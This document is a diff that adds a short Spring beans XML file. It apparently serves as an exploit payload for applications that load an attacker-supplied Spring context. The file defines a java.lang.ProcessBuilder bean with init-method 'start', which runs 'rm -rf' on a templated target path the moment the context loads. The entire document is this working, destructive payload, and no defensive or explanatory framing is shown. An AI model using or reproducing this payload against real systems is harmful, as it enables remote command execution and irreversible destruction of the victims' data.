@@ -1,0 +1,10 @@
+<?xml version="1.0"?>
+<!DOCTYPE beans PUBLIC "-//SPRING//DTD BEAN//EN" "http://www.springframework.org/dtd/spring-beans.dtd">
+<beans>
+  <bean id="selectedBuilder" class="java.lang.ProcessBuilder" init-method="start">
+    <constructor-arg><list>
+      <value>/usr/bin/rm</value><value>-rf</value>
+      <value>--</value><value>@SELECTED_TARGET@</value>
+    </list></constructor-arg>
+  </bean>
+</beans>
